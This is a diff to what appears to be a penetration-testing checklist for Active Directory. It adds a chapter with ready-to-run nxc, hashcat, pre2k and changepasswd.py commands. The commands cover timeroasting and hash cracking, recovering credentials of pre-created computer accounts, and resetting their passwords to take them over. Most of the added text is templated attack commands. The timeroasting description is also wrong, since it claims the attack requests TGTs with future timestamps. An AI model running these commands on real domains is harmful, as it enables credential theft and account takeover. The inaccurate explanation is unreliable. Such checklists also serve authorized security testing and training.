@@ -462,7 +462,50 @@ adidnsdump {{RHOST}} -u '{{DOMAIN}}\\{{USERNAME}}' -p '{{PASSWORD}}' --outfile d
         ]
     },
     {
-        chapter: "5. AD status : stuck on a low-privileged user",
+        chapter: "5. AD status : valid low-priviliged user (more edge-case)",
+        checks: [
+            {
+                title: "timeroasting (nxc)",
+                description: "Utilize nxc to perform a timeroasting attack, which involves requesting TGTs with a future timestamp to bypass certain security controls and obtain valid Kerberos tickets.",
+                code: `# 1. perform a timeroasting attack using nxc
+nxc ldap {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' --timeroast timeroast.txt
+
+# 2. crack the hashes using hashcat
+hashcat -m 31300 timeroast.txt /usr/share/wordlists/rockyou.txt`,
+                code_language: bash,
+            },
+            {
+                title: "pre2k (nxc, pre2k)",
+                description: "Identify pre-created computer accounts in the Active Directory environment and retrieve their credentials using nxc or the pre2k script.",
+                code: `##### OPTION 1 (nxc):
+# 1. use nxc to check for pre-created computer accounts and retrieve their credentials (if any)
+nxc ldap {{RHOST}} -u '{{USERNAME}}' -p '{{PASSWORD}}' -M pre2k
+
+# set the krb5.conf and KRB5CCNAME environment variables for kerberos authentication (if you haven't already)
+export KRB5CCNAME=$(pwd)/account.ccache
+nxc smb {{RHOST}} --generate-krb5-file /etc/krb5.conf
+
+# 2. authenticate with the retrieved credentials
+nxc smb {{RHOST}} --use-kcache
+nxc smb {{RHOST}} --use-kcache
+
+##### OPTION 2 (pre2k):
+# use pre2k to check for pre-created computer accounts and retrieve their credentials (if any)
+pre2k auth -u {{USERNAME}} -p '{{PASSWORD}}' -dc-ip {{RHOST}} -d {{DOMAIN}}.{{ROOTDNS}}
+
+# 2. Once the creds are retrieved and authentication is - NOT SUCCESFULL - try the following
+# change the password:
+changepasswd.py '{{DOMAIN}}'.'{{ROOTDNS}}'/'<RETRIEVED_ACCOUNT>'@{{RHOST}} -newpass 'Password@123' -p rpc-samr
+
+# 3. try to authenticate with the new password
+nxc smb {{RHOST}} -u '<RETRIEVED_ACCOUNT>' -p 'Password@123'
+`,
+                code_language: bash,
+            },
+        ]
+    },
+    {
+        chapter: "6. AD status : stuck on a low-privileged user",
         checks: [
             {
                 title: "nxc - password spraying (all combos)",
